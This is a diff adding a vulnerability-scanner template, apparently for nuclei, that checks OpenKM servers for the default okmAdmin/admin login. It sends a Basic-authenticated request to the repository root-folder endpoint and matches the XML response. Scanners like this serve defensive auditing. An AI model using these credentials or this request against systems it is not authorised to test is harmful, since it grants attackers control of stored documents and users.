@@ -1,0 +1,41 @@
+id: openkm-default-login
+name: OpenKM - Default Login
+author: s4e-io
+severity: high
+description: OpenKM Community Edition contains a default login caused by the initial database script creating the okmAdmin account with ROLE_ADMIN and the password admin without forcing a change, letting remote attackers read, change or delete every document and manage users and configuration.
+tags:
+- openkm
+- default-login
+- nuclei
+references:
+- https://hub.docker.com/r/openkm/openkm-ce
+- https://docs.openkm.com/kcenter/view/okm-6.3-com/using-docker.html
+- https://github.com/openkm/document-management-system/blob/v6.3.12/src/main/resources/default.sql
+info:
+  cwe-id: CWE-522
+  cvss-score: 8.3
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+  imported-from: nuclei
+variables:
+  username: okmAdmin
+  password: admin
+requests:
+- raw:
+  - 'GET /OpenKM/services/rest/repository/getRootFolder HTTP/1.1
+
+    Host: {{Host}}
+
+    Authorization: Basic b2ttQWRtaW46YWRtaW4=
+
+
+    '
+  redirects: true
+  max-redirects: 2
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - contains_all(body, "<folder>", "<path>/okm:root</path>", "<permissions>")
+    - contains(content_type, "xml")
+    - status_code == 200
